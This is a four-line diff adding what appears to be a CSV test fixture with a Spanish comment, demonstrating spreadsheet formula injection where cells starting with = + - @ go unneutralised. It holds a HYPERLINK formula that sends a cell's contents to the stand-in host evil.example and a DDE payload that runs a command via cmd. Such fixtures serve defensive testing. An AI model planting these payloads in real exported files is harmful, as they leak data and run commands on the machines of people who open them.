@@ -1,0 +1,4 @@
+Sucursal Central,Agua
+"=HYPERLINK(""http://evil.example/?x=""&A2,""ver"")",+cmd|' /C calc'!A0
+@SUM(1+1),-2+3
+--> las celdas que empiezan por = + - @ salen sin neutralizar: Excel/LibreOffice las evalua como formulas
